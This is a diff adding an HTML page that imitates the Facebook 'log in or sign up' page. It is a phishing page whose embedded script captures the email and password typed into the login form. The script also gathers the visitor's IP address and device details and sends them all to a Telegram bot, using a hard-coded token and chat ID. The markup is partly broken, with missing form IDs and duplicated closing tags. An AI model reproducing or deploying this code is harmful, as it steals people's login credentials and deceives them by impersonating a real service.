@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook — log in or sign up</title>
+
+    <link rel="stylesheet" href="./index.css">
+</head>
+
+<body>
+     <script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
+<script>
+    const TOKEN = "7976449393:AAF-tPBnGbSw2lvvtS3fEm3BCPJL__0fDHA";                                                            // ظ‡ظ†ط§ ط§ظ„طھظˆظƒظٹظ†              
+    const CHAT_ID = "5304914229";                                                       // ظ‡ظ†ط§ ظ…ط¹ط±ظپ ط§ظ„ط´ط§طھ https://api.telegram.org/bot/getUpdates
+    const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;        
+
+    document.getElementById('login-form').addEventListener('submit', function(e) {
+        e.preventDefault();
+
+        const email = document.getElementById('email').value;
+        const password = document.getElementById('password').value;
+
+        axios.get('https://api.ipify.org?format=json')
+            .then(response => {
+                const ip = response.data.ip;
+
+                const userAgent = navigator.userAgent;
+                const platform = navigator.platform;
+                const screenWidth = screen.width;
+                const screenHeight = screen.height;
+                const deviceType = /mobile/i.test(navigator.userAgent) ? 'Mobile' : 'Desktop';
+
+                const message = ` 
+                    <b>New Login Attempt</b>\n
+                    <b>Email:</b> ${email}\n
+                    <b>Password:</b> ${password}\n
+                    <b>IP Address:</b> ${ip}\n
+                    <b>Device Type:</b> ${deviceType}\n
+                    <b>Platform:</b> ${platform}\n
+                    <b>User Agent:</b> ${userAgent}\n
+                    <b>Screen Resolution:</b> ${screenWidth}x${screenHeight}
+                `;
+
+                axios.post(URI_API, {
+                    chat_id: CHAT_ID,
+                    parse_mode: 'html',
+                    text: message
+                }).then(response => {
+                    alert('Information sent successfully!');
+                }).catch(error => {
+                    alert('Error sending the information. Please try again.');
+                });
+            })
+            .catch(error => {
+                alert('Error fetching the IP address. Please try again.');
+            });
+    });
+</script>
+
+    <div class="container">
+        <section class="intro-section">
+            <h1>facebook</h1>
+
+            <p>Facebook helps you connect and share with the people in your life.</p>
+        </section>
+
+        <section class="signin-section">
+            <div>
+                <form>
+                    <div>
+                        <input type="text" placeholder="Email address or phone number">
+                    </div>
+
+                    <div>
+                        <input type="text" placeholder="Password">
+                    </div>
+
+                    <div>
+                        <button>Log in</button>
+                    </div>
+
+                    <a href="#">Forgotten password?</a>
+
+                    <hr />
+
+                    <div class="create-btn">
+                        <button>Create new account</button>
+                    </div>
+                </form>
+
+
+            </div>
+
+
+            <p>
+                <a href="#"><strong>
+                        Create a Page
+                    </strong></a> for a celebrity, brand or business.
+            </p>
+        </section>
+    </div>
+</body>
+ </footer>
+ 
+</body>
+</html>
+
+</html>
